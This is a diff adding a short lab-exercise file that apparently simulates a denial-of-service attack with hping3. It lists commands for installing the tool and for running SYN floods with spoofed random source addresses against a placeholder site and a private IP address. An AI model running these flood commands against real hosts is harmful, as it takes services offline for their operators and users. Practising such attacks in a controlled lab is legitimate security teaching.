@@ -1,0 +1,13 @@
+Experiment no. 6: DoS Attack Simulation using hping3
+
+Step 1: Installation of hping
+        sudo apt-get install hping3 -y 
+        sudo hping3 -c 10000 -d 120 -S -w 64 -p 21 --flood --rand-source www.hping3testsite.com
+
+Step 2: DoS hping3 with random source IP
+        sudo hping3 -S --flood -V www.hping3testsite.com
+        sudo hping3 -S -P -U --flood -V --rand-source www.hping3testsite.com
+        ping 192.168.96.16
+	sudo hping3 192.168.96.16
+        sudo hping3 192.168.96.16 --flood -p 80
+	
